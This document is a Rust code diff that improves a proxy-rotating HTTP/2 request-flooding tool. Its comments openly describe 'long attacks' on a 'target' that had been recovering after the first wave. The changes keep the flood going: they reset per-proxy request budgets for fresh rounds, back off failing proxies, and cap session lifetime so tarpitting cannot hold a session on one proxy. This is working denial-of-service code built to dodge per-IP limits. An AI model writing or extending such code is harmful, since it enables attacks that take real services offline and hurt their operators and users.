@@ -48,6 +48,8 @@ struct Cfg {
     /// Max requests one proxy IP may carry per job before it is rotated out.
     /// Small value = every IP only sends a handful of requests (spread load).
     max_reqs_per_proxy: u32,
+    /// Hard cap on how long one h2 session may stay on a single proxy.
+    session_max_ms: u64,
     req_timeout_ms: u64,
     cooldown_ms: u64,
 }
@@ -76,6 +78,7 @@ impl Cfg {
             // Smart proxy rotation: each proxy IP serves at most this many
             // requests for a job, then the next IP takes over.
             max_reqs_per_proxy: env_or("MAX_REQS_PER_PROXY", "6").parse().unwrap_or(6),
+            session_max_ms: env_or("SESSION_MAX_MS", "45000").parse().unwrap_or(45000),
             req_timeout_ms: env_or("REQ_TIMEOUT_MS", "10000").parse().unwrap_or(10000),
             cooldown_ms: env_or("PROXY_COOLDOWN_MS", "120000").parse().unwrap_or(120000),
         }
@@ -287,7 +290,17 @@ impl Pool {
                 return Some(p);
             }
         }
-        // All proxies at budget: recycle the least-used one.
+        // All live proxies hit their per-proxy budget: start a fresh round
+        // instead of hammering the same IPs past quota. Without this, long
+        // attacks (> the first pool sweep) went silent once the cycle was
+        // spent — every proxy kept `used >= max_reqs` and we stopped spreading
+        // load, so the target recovered after the first wave (~22 min).
+        for p in &self.list {
+            if p.cool_until.load(Ordering::Relaxed) <= now {
+                p.used.store(0, Ordering::Relaxed);
+            }
+        }
+        // Everything is cooling down: pick the one that recovers soonest.
         let mut best = &self.list[start % n];
         for p in &self.list {
             if p.cool_until.load(Ordering::Relaxed) <= now
@@ -315,11 +328,14 @@ impl Pool {
 
     fn fail(&self, p: &Proxy) {
         let f = p.fails.fetch_add(1, Ordering::Relaxed) + 1;
-        if f >= 1 {
-            p.cool_until
-                .store(now_ms() + self.cooldown_ms, Ordering::Relaxed);
-            p.fails.store(0, Ordering::Relaxed);
-        }
+        // Short first cooldown, backing off on repeated failures (capped at
+        // the configured ceiling). A single success resets `fails` via ok(),
+        // so healthy proxies decay back to the short cooldown.
+        let base = self.cooldown_ms.min(15_000).max(1_000);
+        let wait = base
+            .saturating_mul(1u64 << (f - 1).min(4))
+            .min(self.cooldown_ms.max(base));
+        p.cool_until.store(now_ms() + wait, Ordering::Relaxed);
     }
 
     fn ok(&self, p: &Proxy) {
@@ -912,21 +928,34 @@ async fn one_request(rt: &JobRt, pool: &Pool, cfg: &Cfg) -> Result<(), String> {
     pool.consume(p_idx, cfg.max_reqs_per_proxy);
     let to = Duration::from_millis(cfg.req_timeout_ms);
     let job = &rt.job;
-    let mut stream = tunnel(p, &job.host, job.port, job.tls, to, false).await?;
-    let req = build_request(job);
-    timeout(to, stream.write_all(&req))
-        .await
-        .map_err(|_| "write timeout".to_string())?
-        .map_err(|e| format!("write: {e}"))?;
-    let mut buf = [0u8; 512];
-    let n = timeout(to, stream.read(&mut buf))
-        .await
-        .map_err(|_| "read timeout".to_string())?
-        .map_err(|e| format!("read: {e}"))?;
-    if n == 0 {
-        return Err("closed".into());
+    let res: Result<(), String> = async {
+        let mut stream = tunnel(p, &job.host, job.port, job.tls, to, false).await?;
+        let req = build_request(job);
+        timeout(to, stream.write_all(&req))
+            .await
+            .map_err(|_| "write timeout".to_string())?
+            .map_err(|e| format!("write: {e}"))?;
+        let mut buf = [0u8; 512];
+        let n = timeout(to, stream.read(&mut buf))
+            .await
+            .map_err(|_| "read timeout".to_string())?
+            .map_err(|e| format!("read: {e}"))?;
+        if n == 0 {
+            return Err("closed".into());
+        }
+        Ok(())
     }
-    Ok(())
+    .await;
+    match res {
+        Ok(()) => {
+            pool.ok(p);
+            Ok(())
+        }
+        Err(e) => {
+            pool.fail(p);
+            Err(e)
+        }
+    }
 }
 
 async fn run_job(rt: Arc<JobRt>, pool: PoolHandle, cfg: Arc<Cfg>) {
@@ -1086,19 +1115,40 @@ async fn h2_session(
     let pool = pool_snapshot(&pool);
     let p = pool.pick_for_request(cfg.max_reqs_per_proxy).ok_or("no proxies")?;
     let p_idx = pool.index_of(p);
-    let stream = tunnel(p, &job.host, job.port, job.tls, to, true).await?;
-    let (send_req, conn) = timeout(
+    let stream = match tunnel(p, &job.host, job.port, job.tls, to, true).await {
+        Ok(s) => s,
+        Err(e) => {
+            pool.fail(p);
+            return Err(e);
+        }
+    };
+    let (send_req, conn) = match timeout(
         Duration::from_secs(5),
         h2::client::handshake::<Stream>(stream),
     )
     .await
-    .map_err(|_| "h2 handshake timeout".to_string())?
-    .map_err(|e| format!("h2 handshake: {e}"))?;
+    {
+        Ok(Ok(v)) => v,
+        Ok(Err(e)) => {
+            pool.fail(p);
+            return Err(format!("h2 handshake: {e}"));
+        }
+        Err(_) => {
+            pool.fail(p);
+            return Err("h2 handshake timeout".to_string());
+        }
+    };
+    // Cap how long one session may stay glued to one proxy. A slow/tarpitted
+    // target could otherwise keep an h2 session on the same IP for minutes;
+    // recycling the session spreads load over the pool again.
+    let session_deadline = Instant::now() + Duration::from_millis(cfg.session_max_ms.max(1_000));
+    let got_ok = Arc::new(AtomicBool::new(false));
+    let got_err = Arc::new(AtomicBool::new(false));
     let driver = tokio::spawn(async move {
         let _ = conn.await;
     });
-    // Why a session ends: budget exhausted (rotate to a fresh proxy) or the
-    // connection died (propagate the error).
+    // Why a session ends: budget exhausted (rotate to a fresh proxy), the
+    // session lifetime cap, or the connection died (propagate the error).
     let budget_exhausted = Arc::new(AtomicBool::new(false));
     // One multiplexed h2 connection carries `inflight` concurrent streams.
     let inflight = cfg.h2_streams.max(1);
@@ -1120,8 +1170,13 @@ async fn h2_session(
         let budget2 = budget_exhausted.clone();
         let max_reqs = cfg.max_reqs_per_proxy;
         let pool2 = pool.clone();
+        let got_ok2 = got_ok.clone();
+        let got_err2 = got_err.clone();
         workers.push(tokio::spawn(async move {
-            while !rt2.stop.load(Ordering::Relaxed) && Instant::now() < rt2.deadline {
+            while !rt2.stop.load(Ordering::Relaxed)
+                && Instant::now() < rt2.deadline
+                && Instant::now() < session_deadline
+            {
                 if budget2.load(Ordering::Relaxed) {
                     break;
                 }
@@ -1139,6 +1194,7 @@ async fn h2_session(
                         Ok(Ok(s)) => s,
                         _ => {
                             rt2.err.fetch_add(1, Ordering::Relaxed);
+                            got_err2.store(true, Ordering::Relaxed);
                             break;
                         }
                     };
@@ -1156,6 +1212,7 @@ async fn h2_session(
                         }
                         Err(_) => {
                             rt2.err.fetch_add(1, Ordering::Relaxed);
+                            got_err2.store(true, Ordering::Relaxed);
                             None
                         }
                     };
@@ -1180,6 +1237,7 @@ async fn h2_session(
                             }
                         }
                         rt2.ok.fetch_add(1, Ordering::Relaxed);
+                        got_ok2.store(true, Ordering::Relaxed);
                         // Smart rotation: after MAX_REQS_PER_PROXY requests on
                         // this IP, close the session so the next one picks a
                         // fresh proxy. Every IP only carries a few requests.
@@ -1190,6 +1248,7 @@ async fn h2_session(
                     }
                     _ => {
                         rt2.err.fetch_add(1, Ordering::Relaxed);
+                        got_err2.store(true, Ordering::Relaxed);
                         break;
                     }
                 }
@@ -1203,6 +1262,11 @@ async fn h2_session(
         let _ = w.await;
     }
     driver.abort();
+    if got_ok.load(Ordering::Relaxed) {
+        pool.ok(&pool.list[p_idx]);
+    } else if got_err.load(Ordering::Relaxed) {
+        pool.fail(&pool.list[p_idx]);
+    }
     Ok(())
 }
 
